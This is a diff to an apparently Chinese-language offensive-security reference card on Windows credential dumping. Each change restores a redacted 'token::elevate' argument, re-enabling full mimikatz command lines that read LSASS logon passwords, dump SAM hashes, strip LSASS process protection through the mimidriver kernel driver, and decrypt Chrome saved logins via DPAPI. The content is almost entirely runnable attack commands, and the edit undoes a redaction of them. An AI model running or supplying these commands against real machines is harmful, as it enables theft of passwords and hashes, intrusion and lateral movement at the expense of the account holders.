@@ -37,7 +37,7 @@ Web 开放目录 / `.env` / `.claude` / Index of **不走本卡**，走 `sensiti
 
 # 方法二：mimikatz 直接读（内存操作）
 .\mimikatz.exe "privilege::debug" "sekurlsa::logonpasswords" "exit"
-.\mimikatz.exe "privilege::debug" "token:<REDACTED>" "sekurlsa::logonpasswords" "lsadump::sam" "exit"
+.\mimikatz.exe "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "lsadump::sam" "exit"
 
 # 方法三：从 dump 文件离线分析
 .\mimikatz.exe "privilege::debug" "sekurlsa::minidump lsass.dmp" "sekurlsa::logonPasswords" "exit"
@@ -65,7 +65,7 @@ pypykatz lsa minidump lsass.dmp
 
 # 方法二：mimikatz + mimidriver（需加载内核驱动）
 .\mimikatz.exe "!+" "!processprotect /process:lsass.exe /remove" \
-  "privilege::debug" "token:<REDACTED>" "sekurlsa::logonpasswords" \
+  "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" \
   "!processprotect /process:lsass.exe" "!-" "exit"
 # 需要 mimidriver.sys 在同目录
 ```
@@ -117,7 +117,7 @@ impersonate_token <domain>\\<user>
 .\SharpDPAPI.exe rdg              # 解密 Remote Desktop Gateway 密码
 
 # mimikatz DPAPI
-.\mimikatz.exe "privilege::debug" "token:<REDACTED>" \
+.\mimikatz.exe "privilege::debug" "token::elevate" \
   "dpapi::chrome /in:\"%localappdata%\Google\Chrome\User Data\Default\Login Data\" /unprotect" "exit"
 
 # dpapi masterkey（域控可解密所有用户）
